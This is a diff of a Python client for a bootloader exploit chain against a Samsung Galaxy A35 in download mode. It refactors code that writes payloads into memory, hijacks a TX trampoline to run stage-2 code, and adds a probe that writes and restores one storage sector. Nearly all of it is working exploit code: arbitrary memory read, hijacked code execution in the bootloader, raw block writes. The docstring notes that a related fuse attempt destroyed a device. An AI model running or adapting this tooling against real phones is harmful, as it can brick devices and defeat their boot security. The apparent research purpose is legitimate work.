@@ -5,12 +5,14 @@ Port of the hardware-verified s5e8835 primitives from
 bitiza/m356b-key2-research ``tools/m35_exec.py`` to the Galaxy A35 5G
 (build A356EXXUBEZJ2, ``sboot.bin`` sha256 ``5a84f29a...fe3c``).
 
-This client only implements:
+This client implements:
   * arbitrary read through the PIT source pointer,
-  * booting a small test payload at the big-RX base through the TX trampoline.
+  * booting a small test payload at the big-RX base through the TX trampoline,
+  * MMU-on text stage-2 probes (blk_bread; optional single-sector
+    blk_bwrite + restore on a disposable partition).
 
-There is NO fuse, NO OTP access and NO UFS write in this file.  The KEY2 fuse
-is irreversible and the only s5e8835 attempt destroyed its device
+There is NO fuse and NO OTP access in this file.  The KEY2 fuse is irreversible
+and the only s5e8835 attempt destroyed its device
 (docs/M35_FUSE_ATTEMPT_1.md in m356b-key2-research).
 """
 import argparse
@@ -33,6 +35,7 @@ except Exception:  # Linux/macOS or a system libusb
     BACKEND = None
 
 import payloads
+import pit_info
 
 HERE = Path(__file__).resolve().parent
 PROFILE = json.loads((HERE.parent / "profile" / "a35-s5e8835.json").read_text())
@@ -872,6 +875,73 @@ def action_smp_hook(port, trace=False, resume=False):
     return 1
 
 
+def _stage_and_stream(session, payload, nframes, tag="[s2]"):
+    """Stage `payload`, arm the TX trampoline, poll until its frames arrive.
+
+    The arming cursor-walk write is applied asynchronously by the download
+    worker: keep sending pkt(102,0) every 0.5 s (max 40) until the normal
+    `66 00 00 00` reply stops and the first stage-2 frame arrives.  Then
+    only read the remaining frames on the same open port (closing the COM
+    port could discard queued frames).
+    """
+    ctx = session.build_context(MMU_DISABLE, LDP_BR_X2, LDP_BR_X2,
+                                STACK_ADDR, CLEAN_DCACHE, SPSR_EL1H_MASKED)
+    stack = struct.pack("<QQ", 0, OUT_BASE) + bytes(0x10)
+    session.enter_compressed()
+    cursor = 0
+    for addr, data in ((OUT_BASE, payload),
+                       (CTX_ADDR, ctx),
+                       (STACK_ADDR, stack),
+                       (REPLY_PTR, struct.pack("<Q", CTX_ADDR)[:6])):
+        cursor = session.write_mem(cursor, addr, data)
+    session.reset_cursor()
+    print(f"{tag} arm {TX_TRAMPOLINE:#x} <- {CONTEXT_RESTORE:#x}", flush=True)
+    frames = []
+    try:
+        reply = session.write_mem(0, TX_TRAMPOLINE,
+                                  struct.pack("<Q", CONTEXT_RESTORE), raw=True)
+        print(f"{tag} arm reply {reply.hex(' ')}", flush=True)
+    except Exception as exc:
+        print(f"{tag} arm transport ended: {type(exc).__name__}: {exc}",
+              flush=True)
+        return frames
+    if reply[:4] != b"\x66\x00\x00\x00":
+        # The payload can fire on the arming reply itself: first frame.
+        frames.append(reply)
+
+    attempts = 0
+    triggered = bool(frames)
+    while len(frames) < nframes:
+        if not triggered:
+            if attempts:
+                time.sleep(0.5)
+            try:
+                session.d.out(pkt(102, 0), timeout=5000)
+            except Exception as exc:
+                print(f"{tag} trigger write failed: "
+                      f"{type(exc).__name__}: {exc}", flush=True)
+                break
+            triggered = True
+        try:
+            frame = session.d.inp(8, timeout=3000 if not frames else 20000)
+        except Exception as exc:
+            print(f"{tag} read stopped after {len(frames)} frames "
+                  f"({attempts} trigger attempts): "
+                  f"{type(exc).__name__}: {exc}", flush=True)
+            break
+        if not frames and frame[:4] == b"\x66\x00\x00\x00":
+            attempts += 1
+            triggered = False
+            if attempts >= 40:
+                print(f"{tag} hijack never fired (only normal replies)",
+                      flush=True)
+                break
+            print(f"{tag} normal reply first - re-triggering", flush=True)
+            continue
+        frames.append(frame)
+    return frames
+
+
 def action_text_blk_probe(port, trace=False):
     """Text stage-2 probe: copy code into LK text, re-enable the MMU, blk_bread.
 
@@ -890,68 +960,7 @@ def action_text_blk_probe(port, trace=False):
     payload = payloads.text_stage_payload(stage2)
     print(f"[s2] stage2 {len(stage2)}B at {payloads.TEXT_STAGE2_ADDR:#x}; "
           f"writer payload {len(payload)}B", flush=True)
-
-    ctx = session.build_context(MMU_DISABLE, LDP_BR_X2, LDP_BR_X2,
-                                STACK_ADDR, CLEAN_DCACHE, SPSR_EL1H_MASKED)
-    stack = struct.pack("<QQ", 0, OUT_BASE) + bytes(0x10)
-    session.enter_compressed()
-    cursor = 0
-    for addr, data in ((OUT_BASE, payload),
-                       (CTX_ADDR, ctx),
-                       (STACK_ADDR, stack),
-                       (REPLY_PTR, struct.pack("<Q", CTX_ADDR)[:6])):
-        cursor = session.write_mem(cursor, addr, data)
-    session.reset_cursor()
-    print(f"[s2] arm {TX_TRAMPOLINE:#x} <- {CONTEXT_RESTORE:#x}", flush=True)
-    frames = []
-    try:
-        reply = session.write_mem(0, TX_TRAMPOLINE,
-                                  struct.pack("<Q", CONTEXT_RESTORE), raw=True)
-        print(f"[s2] arm reply {reply.hex(' ')}", flush=True)
-    except Exception as exc:
-        print(f"[s2] arm transport ended: {type(exc).__name__}: {exc}",
-              flush=True)
-        return 1
-    if reply[:4] != b"\x66\x00\x00\x00":
-        # The payload can fire on the arming reply itself: first frame.
-        frames.append(reply)
-
-    # Otherwise it fires on the next command: its first frame replaces that
-    # command's normal reply.  The arming cursor-walk write is applied
-    # asynchronously, so keep polling with a delay until it has landed (3
-    # immediate triggers missed; a trigger ~1 s later fired).
-    # Keep the same session/port: closing and reopening could drop queued
-    # frames.  After the first real frame arrives, only read.
-    attempts = 0
-    triggered = bool(frames)
-    while len(frames) < 9:
-        if not triggered:
-            if attempts:
-                time.sleep(0.5)
-            try:
-                session.d.out(pkt(102, 0), timeout=5000)
-            except Exception as exc:
-                print(f"[s2] trigger write failed: "
-                      f"{type(exc).__name__}: {exc}", flush=True)
-                break
-            triggered = True
-        try:
-            frame = session.d.inp(8, timeout=3000 if not frames else 20000)
-        except Exception as exc:
-            print(f"[s2] read stopped after {len(frames)} frames "
-                  f"({attempts} trigger attempts): "
-                  f"{type(exc).__name__}: {exc}", flush=True)
-            break
-        if not frames and frame[:4] == b"\x66\x00\x00\x00":
-            attempts += 1
-            triggered = False
-            if attempts >= 40:
-                print("[s2] hijack never fired (only normal replies)",
-                      flush=True)
-                break
-            print("[s2] normal reply first - re-triggering", flush=True)
-            continue
-        frames.append(frame)
+    frames = _stage_and_stream(session, payload, 9)
     for idx, frame in enumerate(frames):
         value = int.from_bytes(frame, "little")
         label = {0: "magic", 1: "sctlr_el1", 2: "ttbr0_el1", 3: "tcr_el1",
@@ -978,6 +987,59 @@ def action_text_blk_probe(port, trace=False):
         print(f"[s2] vs local sboot.bin head: "
               f"{'MATCH' if data == expected else 'MISMATCH'}")
     return 0
+
+
+def action_text_write_probe(port, trace=False, part_name=b"fmp_selftest"):
+    """Text stage-2 single-sector blk_bwrite -> blk_bread -> restore probe.
+
+    Target is a disposable 1-block PIT partition (default `fmp_selftest`),
+    derived from the runtime PIT: sector = start_block * 8 (PIT blocks are
+    4096 bytes, block I/O uses 512-byte sectors).  The stage-2 reads the
+    original sector, writes a 32-byte pattern + 0xA5 filler, reads it back,
+    compares, and writes the saved original back and verifies the restore.
+
+    No OTP, no fuse, never writes CACHE/bootloader.
+    """
+    session = Session(port, trace)
+    session.handshake()
+    parts = pit_info.parse(session.pit)
+    target = next((p for p in parts if p["name"].encode() == part_name), None)
+    if target is None:
+        print(f"[s2w] partition {part_name!r} not in PIT", flush=True)
+        return 1
+    if target["blocks"] < 1 or target["lun"] != 0:
+        print(f"[s2w] unsafe target {target}", flush=True)
+        return 1
+    start = target["start"] * 8
+    print(f"[s2w] target {part_name.decode()}: lun={target['lun']} "
+          f"sector={start:#x} count=1 (512 B), restore enabled", flush=True)
+    stage2 = payloads.stage2_write_probe(start=start, count=1)
+    payload = payloads.text_stage_payload(stage2)
+    print(f"[s2w] stage2 {len(stage2)}B at {payloads.TEXT_STAGE2_ADDR:#x}; "
+          f"writer payload {len(payload)}B", flush=True)
+    frames = _stage_and_stream(session, payload, 16, tag="[s2w]")
+    for idx, frame in enumerate(frames):
+        print(f"[s2w] frame {idx:2}: {frame.hex(' ')}  "
+              f"u64={int.from_bytes(frame, 'little'):#018x}", flush=True)
+    if len(frames) < 16 or frames[0] != b"S2WRITE!":
+        print(f"[s2w] FAIL - got {len(frames)}/16 frames", flush=True)
+        return 1
+    statuses = [int.from_bytes(frames[i], "little") for i in (1, 6, 7, 12, 13)]
+    original = b"".join(frames[2:6])
+    readback = b"".join(frames[8:12])
+    restored = frames[14]
+    match = int.from_bytes(frames[15], "little")
+    print(f"[s2w] statuses (read,write,readback,restore,verify) = "
+          f"{[hex(s) for s in statuses]}", flush=True)
+    print(f"[s2w] original={original.hex(' ')} readback={readback.hex(' ')} "
+          f"match={match} restored={restored.hex(' ')}", flush=True)
+    ok = (all(s == 0 for s in statuses)
+          and readback == payloads.WRITE_PATTERN
+          and match == 1
+          and restored == original[:8])
+    print(f"[s2w] {'PASS - MMU-on block write proven and restored' if ok else 'FAIL'}"
+          , flush=True)
+    return 0 if ok else 1
 
 
 def action_install_hook(port, trace=False):
@@ -1191,6 +1253,9 @@ def main():
     smp.add_argument("--resume", action="store_true",
                      help="attach to a live session without ODIN/LOKE")
     sub.add_parser("text-blk-probe")
+    wtp = sub.add_parser("text-write-probe")
+    wtp.add_argument("--part", default="fmp_selftest",
+                     help="disposable PIT partition (default fmp_selftest)")
     sub.add_parser("slot-names")
     sub.add_parser("patch-registration")
     otp_state = sub.add_parser("otp-state")
@@ -1247,6 +1312,9 @@ def main():
             return action_smp_hook(args.port, args.trace, args.resume)
         if args.cmd == "text-blk-probe":
             return action_text_blk_probe(args.port, args.trace)
+        if args.cmd == "text-write-probe":
+            return action_text_write_probe(args.port, args.trace,
+                                           args.part.encode())
         if args.cmd == "slot-names":
             return action_slot_names(args.port, args.trace)
         if args.cmd == "patch-registration":
